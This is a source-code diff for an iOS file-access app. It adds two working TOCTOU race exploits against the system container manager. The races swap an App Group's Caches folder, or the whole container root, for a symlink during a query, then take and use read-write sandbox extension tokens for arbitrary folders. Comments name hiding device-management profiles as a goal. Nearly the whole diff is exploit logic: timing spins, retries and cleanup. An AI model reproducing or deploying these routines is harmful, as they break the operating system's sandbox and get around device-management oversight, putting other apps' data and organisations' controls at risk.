@@ -17,14 +17,16 @@
 #import "WQCore.h"
 #import "WQAccessSafety.h"
 #import "WQLocalization.h"
-#import "WQHotdog.h"
 #import <dlfcn.h>
 #import <objc/message.h>
 #import <dirent.h>
 #import <errno.h>
 #import <fcntl.h>
+#import <pthread.h>
+#import <stdlib.h>
 #import <string.h>
 #import <stdatomic.h>
+#import <time.h>
 #import <sys/attr.h>
 #import <sys/clonefile.h>
 #import <sys/stat.h>
@@ -129,6 +131,13 @@ NSString *wq_log_text(void)
 
 static NSString *wq_errno(int err) { return [NSString stringWithFormat:@"%s (errno %d)", strerror(err), err]; }
 
+// Detailed grant logging is verbose for the Hide MDM target; other folders
+// only keep the existing summary/error lines so scans don't flood the Log.
+static BOOL wq_verbose_grant_path(NSString *path)
+{
+    return path.length && [path rangeOfString:@"ConfigurationProfiles" options:NSCaseInsensitiveSearch].location != NSNotFound;
+}
+
 #pragma mark - App group
 
 typedef struct __SecTask *SecTaskRef;
@@ -139,9 +148,8 @@ static int64_t wq_query_token_ex(NSString *group, BOOL altFlags, BOOL consumeIt,
                                  BOOL *outReadWrite);
 
 // Sandbox extension tokens are printable text of the form
-// "<sig>;...;com.apple.app-sandbox.read-write;...;01;<path>". hotd0g_wq.py
-// classifies them the same way (token_class) so it can keep looking for a
-// read-write token instead of stopping at a read-only one.
+// "<sig>;...;com.apple.app-sandbox.read-write;...;01;<path>", so a
+// read-write token can be preferred over a read-only one.
 static BOOL wq_token_is_read_write(const char *token, size_t maxLength)
 {
     if (!token || maxLength < 32) return NO;
@@ -320,6 +328,7 @@ typedef const char *(*co_get_path_fn)(void *);
 typedef const char *(*co_get_id_fn)(void *);
 
 static void wq_release_handle(int64_t handle);
+static BOOL wq_grant_opens(NSString *path);
 
 static int64_t wq_query_token_rw(NSString *group, BOOL altFlags, BOOL *outReadWrite)
 {
@@ -410,11 +419,8 @@ BOOL wq_system_areas_reachable(void)
 {
     // worse_query reaches System Data, the system groups and the App Groups
     // parent only on iOS 27; on iOS 26 it reaches the individual app,
-    // extension, daemon and app group containers. hotd0g reaches only the
-    // ConfigurationProfiles system group outside /private/var/mobile, so
-    // where worse_query doesn't exist (iOS 16-18, patched 27.3 beta 2+)
-    // these areas must not be offered either. OS check only: the UI asks on
-    // the main thread, before the App Group has been resolved.
+    // extension, daemon and app group containers. OS check only: the UI asks
+    // on the main thread, before the App Group has been resolved.
     return NSProcessInfo.processInfo.operatingSystemVersion.majorVersion >= 27 && wq_worse_query_supported_os();
 }
 
@@ -482,48 +488,535 @@ static void wq_log_recovery_failure(NSString *libraryPath, int error, NSString *
     wq_log(@"token cache recovery failed: %@; preserved contents retained. Every folder outside WQ Files is refused until this is repaired: Settings → Reset Access Cache.", line);
 }
 
+#pragma mark - worse_query container-root race (iOS 27.3+)
+
+// Apple canonicalizes the App Group data root in iOS 27.3, so the old
+// Library/Caches symlink no longer points the token at another folder. The
+// Caches TOCTOU race races container_query_get_single_result (class 7,
+// part 3, flags 0xA300000000): while containermanagerd resolves
+// <AppGroup>/Library/Caches, Caches is renamed aside and replaced by a
+// symlink to the target. The query then vends a token for the target. This
+// is the same TOCTOU as wq_race_standalone.py and needs no App Group parent
+// grant; Caches is restored after every attempt.
+
+static BOOL wq_race_needs_container_swap(void)
+{
+    // "Always race": the Caches TOCTOU works on iOS 26/27 as well (tested on
+    // 27.2, wins on attempt 0), so use it as the primary route everywhere
+    // worse_query exists. Legacy static symlink stays as fallback only.
+    NSOperatingSystemVersion os = NSProcessInfo.processInfo.operatingSystemVersion;
+    return os.majorVersion >= 26;
+}
+
+static BOOL wq_race_livecontainer(void)
+{
+    return getenv("LC_HOME_PATH") != NULL || NSClassFromString(@"LCSharedUtils") != nil;
+}
+
+typedef struct {
+    void *(*q_create)(void);
+    void (*q_free)(void *);
+    void (*set_class)(void *, uint64_t);
+    void (*set_groups)(void *, xpc_object_t);
+    void (*set_flags)(void *, uint64_t);
+    void (*set_part)(void *, uint64_t);
+    void *(*single)(void *);
+    char *(*c_tok)(void *);
+    const char *(*get_path)(void *);
+    int64_t (*consume)(const char *);
+} WQRaceAPI;
+
+static WQRaceAPI gWQRaceAPI;
+static BOOL gWQRaceAPILoaded;
+
+static BOOL wq_race_load_api(void)
+{
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{
+        memset(&gWQRaceAPI, 0, sizeof(gWQRaceAPI));
+        void *mgr = dlopen("/usr/lib/system/libsystem_containermanager.dylib", RTLD_NOW | RTLD_LOCAL);
+        if (mgr) {
+            gWQRaceAPI.q_create = (void *(*)(void))dlsym(mgr, "container_query_create");
+            gWQRaceAPI.q_free = (void (*)(void *))dlsym(mgr, "container_query_free");
+            gWQRaceAPI.set_class = (void (*)(void *, uint64_t))dlsym(mgr, "container_query_set_class");
+            gWQRaceAPI.set_groups = (void (*)(void *, xpc_object_t))dlsym(mgr, "container_query_set_group_identifiers");
+            gWQRaceAPI.set_flags = (void (*)(void *, uint64_t))dlsym(mgr, "container_query_operation_set_flags");
+            gWQRaceAPI.set_part = (void (*)(void *, uint64_t))dlsym(mgr, "container_query_operation_set_part");
+            gWQRaceAPI.single = (void *(*)(void *))dlsym(mgr, "container_query_get_single_result");
+            gWQRaceAPI.c_tok = (char *(*)(void *))dlsym(mgr, "container_copy_sandbox_token");
+            gWQRaceAPI.get_path = (const char *(*)(void *))dlsym(mgr, "container_object_get_path");
+        }
+        gWQRaceAPI.consume = (int64_t (*)(const char *))dlsym(RTLD_DEFAULT, "sandbox_extension_consume");
+        gWQRaceAPILoaded = gWQRaceAPI.q_create && gWQRaceAPI.q_free && gWQRaceAPI.set_class &&
+            gWQRaceAPI.set_groups && gWQRaceAPI.set_flags && gWQRaceAPI.set_part &&
+            gWQRaceAPI.single && gWQRaceAPI.c_tok && gWQRaceAPI.consume;
+        if (!gWQRaceAPILoaded) {
+            wq_log(@"grant: race API missing symbols (create=%d free=%d class=%d groups=%d flags=%d part=%d single=%d token=%d consume=%d)",
+                   gWQRaceAPI.q_create != NULL, gWQRaceAPI.q_free != NULL, gWQRaceAPI.set_class != NULL,
+                   gWQRaceAPI.set_groups != NULL, gWQRaceAPI.set_flags != NULL, gWQRaceAPI.set_part != NULL,
+                   gWQRaceAPI.single != NULL, gWQRaceAPI.c_tok != NULL, gWQRaceAPI.consume != NULL);
+        } else {
+            wq_log(@"grant: race API loaded (containermanager=%p)", mgr);
+        }
+    });
+    return gWQRaceAPILoaded;
+}
+
+static uint64_t wq_race_now_ns(void)
+{
+    struct timespec ts;
+    clock_gettime(CLOCK_MONOTONIC, &ts);
+    return (uint64_t)ts.tv_sec * 1000000000ULL + (uint64_t)ts.tv_nsec;
+}
+
+static NSString *wq_race_token_path(NSString *token)
+{
+    for (NSString *piece in [token componentsSeparatedByString:@";"]) {
+        if ([piece hasPrefix:@"/"]) return piece;
+    }
+    return @"";
+}
+
+static NSString *gWQRaceGroup;
+static _Atomic int gWQRaceGo;
+static _Atomic uint64_t gWQRaceStartNs;
+static NSString *gWQRaceToken;
+static NSString *gWQRaceResultPath;
+static int gWQRaceHadResult;
+
+static void *wq_race_query_thread(void *argument)
+{
+    (void)argument;
+    @autoreleasepool {
+        gWQRaceToken = nil;
+        gWQRaceResultPath = nil;
+        gWQRaceHadResult = 0;
+        void *query = gWQRaceAPI.q_create();
+        if (!query) {
+            gWQRaceResultPath = @"<q_create failed>";
+            atomic_store_explicit(&gWQRaceStartNs, wq_race_now_ns(), memory_order_relaxed);
+            atomic_store_explicit(&gWQRaceGo, 1, memory_order_release);
+            return NULL;
+        }
+        gWQRaceAPI.set_class(query, 7);
+        xpc_object_t ident = xpc_string_create(gWQRaceGroup.UTF8String);
+        if (!ident) {
+            gWQRaceResultPath = @"<xpc_string_create failed>";
+            gWQRaceAPI.q_free(query);
+            atomic_store_explicit(&gWQRaceStartNs, wq_race_now_ns(), memory_order_relaxed);
+            atomic_store_explicit(&gWQRaceGo, 1, memory_order_release);
+            return NULL;
+        }
+        gWQRaceAPI.set_groups(query, ident);
+        gWQRaceAPI.set_part(query, 3);   // Library/Caches
+        gWQRaceAPI.set_flags(query, 0xA300000000ULL);
+        atomic_store_explicit(&gWQRaceStartNs, wq_race_now_ns(), memory_order_relaxed);
+        atomic_store_explicit(&gWQRaceGo, 1, memory_order_release);
+        void *result = gWQRaceAPI.single(query);
+        if (result) {
+            gWQRaceHadResult = 1;
+            if (gWQRaceAPI.get_path) {
+                const char *path = gWQRaceAPI.get_path(result);
+                if (path && path[0]) gWQRaceResultPath = [NSString stringWithUTF8String:path];
+            }
+            char *token = gWQRaceAPI.c_tok(result);
+            if (token) {
+                gWQRaceToken = [NSString stringWithUTF8String:token];
+                free(token);
+            }
+        }
+        gWQRaceAPI.q_free(query);
+        // xpc_string_create's result is ARC-managed under OS_OBJECT_USE_OBJC;
+        // releasing it manually double-frees inside the autoreleasepool.
+    }
+    return NULL;
+}
+
+// A standalone listdir-equivalent after consuming the token, like
+// wq_race_standalone.py's os.listdir(tgt): a token for the old Caches path
+// (or for something else) is rejected instead of being returned.
+static BOOL wq_race_token_opens_dir(NSString *dir)
+{
+    errno = 0;
+    int fd = open(dir.fileSystemRepresentation, O_RDONLY | O_DIRECTORY | O_CLOEXEC);
+    if (fd >= 0) { close(fd); return YES; }
+    return NO;
+}
+
+static int64_t wq_query_race_rw(NSString *target, NSString *group, int library, BOOL *outReadWrite)
+{
+    if (outReadWrite) *outReadWrite = NO;
+    if (!wq_race_load_api()) { wq_log(@"grant: race API unavailable"); return -1; }
+    if (wq_race_livecontainer()) { wq_log(@"grant: race refused under LiveContainer"); return -1; }
+    // wq_race_standalone.py races a directory: if the requested path is not
+    // one, race its parent so the token covers it.
+    struct stat targetSt;
+    NSString *raceTarget = target;
+    int targetStatError = 0;
+    BOOL targetWasDir = NO;
+    if (stat(target.fileSystemRepresentation, &targetSt) == 0 && S_ISDIR(targetSt.st_mode)) {
+        targetWasDir = YES;
+    } else {
+        targetStatError = errno;
+        NSString *parent = target.stringByDeletingLastPathComponent;
+        if (!parent.length || [parent isEqualToString:target]) {
+            wq_log(@"grant: race target %@ is not a directory and has no parent (stat: %@)", target, wq_errno(targetStatError));
+            return -1;
+        }
+        raceTarget = parent;
+    }
+    if (!group.length || library < 0) {
+        wq_log(@"grant: race missing inputs: group=%@ library=%d", group ?: @"(nil)", library);
+        return -1;
+    }
+    const int attempts = 160;   // wq_race_standalone.py defaults
+    const int maxDelay = 400;   // microseconds
+    int64_t handle = -1;
+    int attemptsRun = 0;
+    BOOL verbose = wq_verbose_grant_path(target);
+    @try {
+        if (verbose) {
+            wq_log(@"grant: race start target=%@ raceTarget=%@ (targetWasDir=%d stat=%@) group=%@ library=%d flags 0x%llX",
+                   target, raceTarget, targetWasDir,
+                   targetWasDir ? @"dir" : wq_errno(targetStatError), group, library,
+                   (unsigned long long)0xA300000000ULL);
+        }
+        for (int attempt = 0; attempt < attempts && handle < 0; attempt++) {
+            attemptsRun = attempt + 1;
+            // Durable marker + clean Caches (a previous attempt/crash restored).
+            if (!WQCacheSwapPrepare(library, raceTarget)) {
+                wq_log(@"grant: race attempt %d could not prepare Caches (%@)", attempt, wq_errno(errno));
+                break;
+            }
+            // Pre-create the symlink so the race window only contains renames.
+            NSString *linkName = [NSString stringWithFormat:@".wq-race-link-%d-%d", getpid(), attempt];
+            struct stat linkSt;
+            if (fstatat(library, linkName.fileSystemRepresentation, &linkSt, AT_SYMLINK_NOFOLLOW) == 0) {
+                if (S_ISLNK(linkSt.st_mode)) unlinkat(library, linkName.fileSystemRepresentation, 0);
+                else {
+                    wq_log(@"grant: race link path %@ is occupied", linkName);
+                    WQCacheSwapRecover(library);
+                    break;
+                }
+            }
+            if (symlinkat(raceTarget.fileSystemRepresentation, library, linkName.fileSystemRepresentation) != 0) {
+                int e = errno;
+                WQCacheSwapRecover(library);
+                wq_log(@"grant: race symlink failed (%@)", wq_errno(e));
+                break;
+            }
+            int delay = (attempt * 2) % maxDelay + (int)arc4random_uniform(2);
+            gWQRaceGroup = group;
+            atomic_store_explicit(&gWQRaceGo, 0, memory_order_relaxed);
+            atomic_store_explicit(&gWQRaceStartNs, 0, memory_order_relaxed);
+            gWQRaceToken = nil;
+            gWQRaceResultPath = nil;
+            gWQRaceHadResult = 0;
+            pthread_t thread;
+            if (pthread_create(&thread, NULL, wq_race_query_thread, NULL) != 0) {
+                unlinkat(library, linkName.fileSystemRepresentation, 0);
+                WQCacheSwapRecover(library);
+                wq_log(@"grant: race query thread could not start");
+                break;
+            }
+            // Spin, like wq_race_standalone.py: a sleep here would delay every
+            // short delay past the query's narrow lookup window.
+            while (!atomic_load_explicit(&gWQRaceGo, memory_order_acquire)) {}
+            uint64_t startNs = atomic_load_explicit(&gWQRaceStartNs, memory_order_relaxed);
+            uint64_t deadline = startNs + (uint64_t)delay * 1000ULL;
+            while (wq_race_now_ns() < deadline) {}
+            errno = 0;
+            int moved = renameatx_np(library, "Caches", library, WQCacheSaved, RENAME_EXCL);
+            int movedError = errno;
+            int linked = -1;
+            int linkError = 0;
+            if (moved == 0) {
+                errno = 0;
+                linked = renameatx_np(library, linkName.fileSystemRepresentation, library, "Caches", RENAME_EXCL);
+                linkError = errno;
+            }
+            pthread_join(thread, NULL);
+            struct stat leftover;
+            if (fstatat(library, linkName.fileSystemRepresentation, &leftover, AT_SYMLINK_NOFOLLOW) == 0 &&
+                S_ISLNK(leftover.st_mode))
+                unlinkat(library, linkName.fileSystemRepresentation, 0);
+            if (!WQCacheSwapRecover(library)) {
+                wq_log(@"grant: race attempt %d Caches recovery failed (%@); preserved contents retained",
+                       attempt, wq_errno(errno));
+                break;
+            }
+            NSString *token = gWQRaceToken;
+            if (!token.length) {
+                BOOL logAttempt = verbose ? (attempt < 5 || attempt % 20 == 0 || moved != 0 || linked != 0)
+                                          : (attempt % 20 == 0);
+                if (logAttempt)
+                    wq_log(@"grant: race attempt %d no token (delay=%d result=%d resultPath=%@ moved=%d/%d linked=%d/%d)",
+                           attempt, delay, gWQRaceHadResult, gWQRaceResultPath ?: @"-",
+                           moved, movedError, linked, linkError);
+                continue;
+            }
+            NSString *tokenPath = wq_race_token_path(token);
+            int64_t consumed = gWQRaceAPI.consume(token.UTF8String);
+            if (consumed < 0) {
+                wq_log(@"grant: race attempt %d token consume failed (%@) path=%@ resultPath=%@",
+                       attempt, wq_errno(errno), tokenPath.length ? tokenPath : @"?",
+                       gWQRaceResultPath ?: @"-");
+                continue;
+            }
+            if (!wq_race_token_opens_dir(raceTarget)) {
+                int openError = errno;
+                if (verbose || attempt < 3 || attempt % 20 == 0)
+                    wq_log(@"grant: race attempt %d token path %@ does not open %@ (%@); retrying (resultPath=%@)",
+                           attempt, tokenPath.length ? tokenPath : @"?", raceTarget, wq_errno(openError),
+                           gWQRaceResultPath ?: @"-");
+                wq_release_handle(consumed);
+                continue;
+            }
+            handle = consumed;
+            BOOL rw = wq_token_is_read_write(token.UTF8String, 4096);
+            if (outReadWrite) *outReadWrite = rw;
+            wq_log(@"grant: race token on attempt %d (delay %d us, rw=%d) covers %@ (resultPath=%@)",
+                   attempt, delay, rw, tokenPath.length ? tokenPath : @"?", gWQRaceResultPath ?: @"-");
+        }
+    } @finally {
+        // If a path above broke out early after a partial swap, make sure the
+        // marker is consumed and Caches is a real directory again.
+        if (!WQCacheSwapRecover(library))
+            wq_log(@"grant: race cleanup could not recover Caches (%@); preserved contents retained", wq_errno(errno));
+    }
+    if (handle < 0)
+        wq_log(@"grant: race failed target=%@ attempts=%d", raceTarget, attemptsRun);
+    return handle;
+}
+
+
+#pragma mark - worse_query container-root race (splork-style, 27.3+ fallback)
+
+// Swaps the App Group container ROOT (rename container -> .wq-rootbackup-...,
+// put a symlink to a staging dir whose Library/Caches -> target in its place)
+// while container_query runs. Needs write access to
+// /private/var/mobile/Containers/Shared/AppGroup (hotd0g grant).
+static int64_t wq_query_race_root(NSString *target, NSString *group, BOOL *outReadWrite)
+{
+    if (outReadWrite) *outReadWrite = NO;
+    if (!wq_race_load_api()) { wq_log(@"grant: race-root API unavailable"); return -1; }
+    if (wq_race_livecontainer()) { wq_log(@"grant: race-root refused under LiveContainer"); return -1; }
+    NSString *container = wq_group_root(group);
+    if (!container.length) { wq_log(@"grant: race-root has no App Group container for %@", group ?: @"(nil)"); return -1; }
+    NSString *parentPath = container.stringByDeletingLastPathComponent;
+    NSString *containerName = container.lastPathComponent;
+    if (![parentPath isEqualToString:@"/private/var/mobile/Containers/Shared/AppGroup"]) {
+        wq_log(@"grant: race-root unsupported container path %@", container);
+        return -1;
+    }
+    int parent = WQOpenDirectoryNoLinks(parentPath);
+    if (parent < 0) {
+        wq_log(@"grant: race-root cannot open %@ (%@)", parentPath, wq_errno(errno));
+        return -1;
+    }
+    BOOL verbose = wq_verbose_grant_path(target);
+    if (verbose)
+        wq_log(@"grant: race-root start target=%@ container=%@ parent=%@", target, container, parentPath);
+    int64_t handle = -1;
+    int attemptsRun = 0;
+    @try {
+        NSString *stageName = [NSString stringWithFormat:@".wq-rootstage-%d", getpid()];
+        NSString *backupName = [NSString stringWithFormat:@".wq-rootbackup-%@", containerName];
+        NSString *linkName = [NSString stringWithFormat:@".wq-rootlink-%d", getpid()];
+        const char *cStage = stageName.fileSystemRepresentation;
+        const char *cBackup = backupName.fileSystemRepresentation;
+        const char *cLink = linkName.fileSystemRepresentation;
+        const char *cContainer = containerName.fileSystemRepresentation;
+
+        // Crash recovery: a leftover backup alone means the container is missing.
+        struct stat st;
+        if (fstatat(parent, cBackup, &st, AT_SYMLINK_NOFOLLOW) == 0) {
+            wq_log(@"grant: race-root restoring leftover backup %@", backupName);
+            if (fstatat(parent, cContainer, &st, AT_SYMLINK_NOFOLLOW) == 0 && S_ISLNK(st.st_mode))
+                unlinkat(parent, cContainer, 0);
+            if (renameatx_np(parent, cBackup, parent, cContainer, RENAME_EXCL) != 0) {
+                wq_log(@"grant: race-root leftover backup could not be restored (%@)", wq_errno(errno));
+                return -1;
+            }
+        }
+        // stage/Library/Caches -> target
+        if (mkdirat(parent, cStage, 0755) != 0 && errno != EEXIST) {
+            wq_log(@"grant: race-root mkdir stage %@ failed (%@)", stageName, wq_errno(errno));
+            return -1;
+        }
+        int stageFd = openat(parent, cStage, O_RDONLY | O_DIRECTORY | O_CLOEXEC);
+        if (stageFd < 0) { wq_log(@"grant: race-root open stage failed (%@)", wq_errno(errno)); return -1; }
+        if (mkdirat(stageFd, "Library", 0755) != 0 && errno != EEXIST) {
+            wq_log(@"grant: race-root mkdir stage/Library failed (%@)", wq_errno(errno));
+            close(stageFd); return -1;
+        }
+        int libFd = openat(stageFd, "Library", O_RDONLY | O_DIRECTORY | O_CLOEXEC);
+        if (libFd < 0) { wq_log(@"grant: race-root open stage/Library failed (%@)", wq_errno(errno)); close(stageFd); return -1; }
+        unlinkat(libFd, "Caches", 0);
+        if (symlinkat(target.fileSystemRepresentation, libFd, "Caches") != 0) {
+            wq_log(@"grant: race-root symlink stage Caches failed (%@)", wq_errno(errno));
+            close(libFd); close(stageFd); return -1;
+        }
+        close(libFd);
+        close(stageFd);
+
+        for (int attempt = 0; attempt < 160 && handle < 0; attempt++) {
+            attemptsRun = attempt + 1;
+            // container must be a real directory and the swap link free
+            if (fstatat(parent, cContainer, &st, AT_SYMLINK_NOFOLLOW) != 0 || !S_ISDIR(st.st_mode)) {
+                wq_log(@"grant: race-root container is not a directory anymore (%@)", wq_errno(errno));
+                break;
+            }
+            unlinkat(parent, cLink, 0);
+            if (symlinkat(cStage, parent, cLink) != 0) {
+                wq_log(@"grant: race-root symlink failed (%@)", wq_errno(errno));
+                break;
+            }
+            int delay = (attempt * 2) % 400 + (int)arc4random_uniform(2);
+            gWQRaceGroup = group;
+            atomic_store_explicit(&gWQRaceGo, 0, memory_order_relaxed);
+            atomic_store_explicit(&gWQRaceStartNs, 0, memory_order_relaxed);
+            gWQRaceToken = nil;
+            gWQRaceResultPath = nil;
+            gWQRaceHadResult = 0;
+            pthread_t thread;
+            if (pthread_create(&thread, NULL, wq_race_query_thread, NULL) != 0) {
+                unlinkat(parent, cLink, 0);
+                wq_log(@"grant: race-root query thread could not start");
+                break;
+            }
+            while (!atomic_load_explicit(&gWQRaceGo, memory_order_acquire)) {}
+            uint64_t startNs = atomic_load_explicit(&gWQRaceStartNs, memory_order_relaxed);
+            uint64_t deadline = startNs + (uint64_t)delay * 1000ULL;
+            while (wq_race_now_ns() < deadline) {}
+            errno = 0;
+            int moved = renameatx_np(parent, cContainer, parent, cBackup, RENAME_EXCL);
+            int movedError = errno;
+            int linked = -1;
+            int linkError = 0;
+            if (moved == 0) {
+                errno = 0;
+                linked = renameatx_np(parent, cLink, parent, cContainer, RENAME_EXCL);
+                linkError = errno;
+            }
+            pthread_join(thread, NULL);
+            // restore container: remove the symlink, put the real dir back
+            if (moved == 0) {
+                if (fstatat(parent, cContainer, &st, AT_SYMLINK_NOFOLLOW) == 0 && S_ISLNK(st.st_mode))
+                    unlinkat(parent, cContainer, 0);
+                if (renameatx_np(parent, cBackup, parent, cContainer, RENAME_EXCL) != 0) {
+                    wq_log(@"grant: race-root restore failed (%@)", wq_errno(errno));
+                    break;
+                }
+            }
+            unlinkat(parent, cLink, 0);
+            NSString *token = gWQRaceToken;
+            if (!token.length) {
+                BOOL logAttempt = verbose ? (attempt < 5 || attempt % 20 == 0 || moved != 0 || linked != 0)
+                                          : (attempt % 20 == 0);
+                if (logAttempt)
+                    wq_log(@"grant: race-root attempt %d no token (delay=%d result=%d resultPath=%@ moved=%d/%d linked=%d/%d)",
+                           attempt, delay, gWQRaceHadResult, gWQRaceResultPath ?: @"-",
+                           moved, movedError, linked, linkError);
+                continue;
+            }
+            NSString *tokenPath = wq_race_token_path(token);
+            int64_t consumed = gWQRaceAPI.consume(token.UTF8String);
+            if (consumed < 0) {
+                wq_log(@"grant: race-root attempt %d token consume failed (%@) path=%@",
+                       attempt, wq_errno(errno), tokenPath.length ? tokenPath : @"?");
+                continue;
+            }
+            if (!wq_race_token_opens_dir(target)) {
+                int openError = errno;
+                if (verbose || attempt < 3 || attempt % 20 == 0)
+                    wq_log(@"grant: race-root attempt %d token path %@ does not open %@ (%@); retrying",
+                           attempt, tokenPath.length ? tokenPath : @"?", target, wq_errno(openError));
+                wq_release_handle(consumed);
+                continue;
+            }
+            handle = consumed;
+            BOOL rw = wq_token_is_read_write(token.UTF8String, 4096);
+            if (outReadWrite) *outReadWrite = rw;
+            wq_log(@"grant: race-root token on attempt %d (delay %d us, rw=%d) covers %@ (resultPath=%@)",
+                   attempt, delay, rw, tokenPath.length ? tokenPath : @"?", gWQRaceResultPath ?: @"-");
+        }
+    } @finally {
+        close(parent);
+    }
+    if (handle < 0)
+        wq_log(@"grant: race-root failed target=%@ attempts=%d", target, attemptsRun);
+    return handle;
+}
+
 static int64_t wq_query_rw(NSString *target, BOOL altFlags, BOOL *outReadWrite)
 {
     if (outReadWrite) *outReadWrite = NO;
-    // worse_query does not exist before iOS 26. Never touch its App Group
-    // cache swap there: on iOS 17/18 hotd0g is the only route.
+    // worse_query does not exist before iOS 26; never touch its App Group
+    // cache swap there.
     if (NSProcessInfo.processInfo.operatingSystemVersion.majorVersion < 26) return -1;
+    BOOL verbose = wq_verbose_grant_path(target);
     NSString *group = wq_app_group();
-    if (!group) return -1;
+    if (!group) { if (verbose) wq_log(@"grant: query %@ has no App Group", target); return -1; }
     NSFileManager *files = NSFileManager.defaultManager;
     NSString *root = wq_group_root(group);
-    if (!root) return -1;
+    if (!root) { if (verbose) wq_log(@"grant: query %@ cannot resolve App Group %@ folder", target, group); return -1; }
     NSString *libraryPath = [root stringByAppendingPathComponent:@"Library"];
-    if (![files createDirectoryAtPath:libraryPath withIntermediateDirectories:YES attributes:nil error:nil]) return -4;
+    if (![files createDirectoryAtPath:libraryPath withIntermediateDirectories:YES attributes:nil error:nil]) {
+        if (verbose) wq_log(@"grant: query %@ cannot create %@ (%@)", target, libraryPath, wq_errno(errno));
+        return -4;
+    }
     int library = WQOpenDirectoryNoLinks(libraryPath);
-    if (library < 0) return -4;
+    if (library < 0) {
+        if (verbose) wq_log(@"grant: query %@ cannot open %@ (%@)", target, libraryPath, wq_errno(errno));
+        return -4;
+    }
     int lock = WQOpenRegularAt(library, ".wq-caches-lock", O_RDWR | O_CREAT, 0600);
     if (lock < 0 || flock(lock, LOCK_EX | LOCK_NB) != 0) {
         // A lock that isn't a regular file (a link or folder another app left)
         // never opens: report it like a blocked cache so wq_grant's automatic
         // repair moves it aside (review DR-08). A busy lock is just busy.
-        BOOL malformed = lock < 0 && (errno == EINVAL || errno == ELOOP || errno == EISDIR);
-        if (malformed) wq_log(@"grant: the access cache lock in the App Group isn't a regular file (%@)", wq_errno(errno));
+        int lockError = errno;
+        BOOL malformed = lock < 0 && (lockError == EINVAL || lockError == ELOOP || lockError == EISDIR);
+        if (malformed) wq_log(@"grant: the access cache lock in the App Group isn't a regular file (%@)", wq_errno(lockError));
+        else if (verbose) wq_log(@"grant: query %@ cannot lock access cache in %@ (%@)", target, libraryPath, wq_errno(lockError));
         if (lock >= 0) close(lock);
         close(library);
         return malformed ? -5 : -4;
     }
     int64_t handle = -4;
     @try {
-        // Keep the exact Caches swap point required by worse_query, but preserve
-        // its original inode and nested contents. Next acquisition recovers an
-        // interrupted swap from the durable marker, before doing another query.
-        if (WQCacheSwapBegin(library, target)) handle = wq_query_token_rw(group, altFlags, outReadWrite);
-        else {
-            // Library/Caches isn't in a state a query can start from, e.g. a
-            // link another worse_query app sharing the App Group left behind
-            // (LiveContainer, issue #65). wq_grant repairs it and asks again.
-            handle = -5;
-            static NSString *lastState;
-            NSString *state = [NSString stringWithFormat:@"%@ (%@)", wq_cache_state(library), wq_errno(errno)];
-            if (![state isEqualToString:lastState]) {
-                lastState = state;
-                wq_log(@"grant: the access cache in the App Group can't start a query: %@", state);
+        BOOL raceMode = wq_race_needs_container_swap();
+        if (verbose)
+            wq_log(@"grant: query %@ mode=%@ group=%@ root=%@ altFlags=%d", target,
+                   raceMode ? @"always-race" : @"legacy", group, root, altFlags);
+        if (raceMode) {
+            // iOS 27.3+: Apple canonicalizes data roots, so the legacy symlink
+            // no longer redirects the token. Race the Caches swap instead.
+            handle = wq_query_race_rw(target, group, library, outReadWrite);
+            if (handle < 0) {
+                wq_log(@"grant: Caches race did not yield a token for %@; trying container-root race", target);
+                handle = wq_query_race_root(target, group, outReadWrite);
+            }
+            if (handle < 0)
+                wq_log(@"grant: container-root race failed too; trying legacy symlink route");
+        }
+        if (handle < 0) {
+            // Keep the exact Caches swap point required by worse_query, but preserve
+            // its original inode and nested contents. Next acquisition recovers an
+            // interrupted swap from the durable marker, before doing another query.
+            if (WQCacheSwapBegin(library, target)) handle = wq_query_token_rw(group, altFlags, outReadWrite);
+            else {
+                // Library/Caches isn't in a state a query can start from, e.g. a
+                // link another worse_query app sharing the App Group left behind
+                // (LiveContainer, issue #65). wq_grant repairs it and asks again.
+                handle = -5;
+                static NSString *lastState;
+                NSString *state = [NSString stringWithFormat:@"%@ (%@)", wq_cache_state(library), wq_errno(errno)];
+                if (![state isEqualToString:lastState]) {
+                    lastState = state;
+                    wq_log(@"grant: the access cache in the App Group can't start a query: %@", state);
+                }
             }
         }
     } @catch (NSException *exception) {
@@ -605,18 +1098,15 @@ static void wq_release_handle(int64_t handle)
     if (!release) release = (ext_release_fn)dlsym(RTLD_DEFAULT, "sandbox_extension_release");
     if (release && handle >= 0) release(handle);
 }
-// Two locks (review Dec 19). gGrantLock guards only the cache (gGrants,
-// gGrantOrder, gGrantGeneration) and is held for a lookup or a store, never
-// while access is requested: a cached folder, or a route change, no longer
-// waits behind a hotd0g request with 3 or 8 s XPC waits. gGrantAcquireLock
-// keeps requests one at a time, as before: worse_query swaps the App Group's
-// Caches folder under a non-blocking flock (a second query at the same time
-// would fail as "busy"), and the remembered query flags and the cache repair
-// rely on it. Order: gGrantAcquireLock, then gGrantLock; never the reverse.
+// Two locks. gGrantLock guards only the cache (gGrants, gGrantOrder) and is
+// held for a lookup or a store, never while access is requested.
+// gGrantAcquireLock keeps requests one at a time: worse_query swaps the App
+// Group's Caches folder under a non-blocking flock (a second query at the
+// same time would fail as "busy"), and the remembered query flags and the
+// cache repair rely on it. Order: gGrantAcquireLock, then gGrantLock; never
+// the reverse.
 static NSRecursiveLock *gGrantLock;
 static NSRecursiveLock *gGrantAcquireLock;
-// Bumped by a route change: a grant requested before it is not stored.
-static uint64_t gGrantGeneration;
 
 static void wq_grants_init(void)
 {
@@ -649,69 +1139,10 @@ static BOOL wq_grant_opens(NSString *path)
 
 static BOOL wq_grant_unchecked(NSString *path);
 
-static NSString *const kWQAccessRoutePref = @"WQAccessRoute";
-
-WQAccessRoute wq_access_route(void)
-{
-    NSInteger v = [NSUserDefaults.standardUserDefaults integerForKey:kWQAccessRoutePref];
-    if (v < WQAccessRouteAuto || v > WQAccessRouteWorseQueryOnly) return WQAccessRouteAuto;
-    return (WQAccessRoute)v;
-}
-
-static NSString *wq_access_route_label(WQAccessRoute route)
-{
-    return route == WQAccessRoutePreferHotdog ? @"prefer hotd0g"
-         : route == WQAccessRouteWorseQueryOnly ? @"worse_query only" : @"automatic";
-}
-
-static void wq_grants_clear(void)
-{
-    wq_grants_init();
-    [gGrantLock lock];
-    for (NSNumber *handle in gGrants.allValues) wq_release_handle(handle.longLongValue);
-    [gGrants removeAllObjects];
-    [gGrantOrder removeAllObjects];
-    [gGrantRW removeAllObjects];
-    gGrantGeneration++;
-    [gGrantLock unlock];
-}
-
-void wq_set_access_route(WQAccessRoute route)
-{
-    BOOL changed = route != wq_access_route();
-    [NSUserDefaults.standardUserDefaults setInteger:route forKey:kWQAccessRoutePref];
